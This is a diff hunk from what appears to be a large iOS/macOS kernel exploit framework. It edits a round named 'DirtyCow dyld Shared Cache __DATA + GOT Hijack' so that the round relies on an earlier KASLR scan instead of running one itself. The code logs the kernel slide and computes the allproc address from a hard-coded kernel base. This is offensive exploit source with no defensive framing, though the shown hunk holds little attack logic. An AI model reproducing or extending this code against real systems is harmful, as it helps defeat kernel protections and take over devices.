@@ -41035,12 +41035,8 @@ void r577_iosurface_bplist_deser(void) {
 void r578_dirtycow_dyld_got(void) {
     rlog("=== Round 578: DirtyCow dyld Shared Cache __DATA + GOT Hijack ===\n\n");
 
-    /* Phase 0: Quick KASLR scan */
-    rlog("--- Phase 0: KASLR scan ---\n");
-    if (!g_kaslr_computed) {
-        extern void scan_kernel_pointers(void);
-        scan_kernel_pointers();
-    }
+    /* Phase 0: Check KASLR (must run KASLR Scan round first) */
+    rlog("--- Phase 0: KASLR check ---\n");
     if (g_kaslr_computed) {
         rlog("KASLR slide: 0x%llx\n", (unsigned long long)g_kaslr_slide);
         rlog("allproc: 0x%llx\n", (unsigned long long)(0xFFFFFFF00AC64000ULL + g_kaslr_slide));
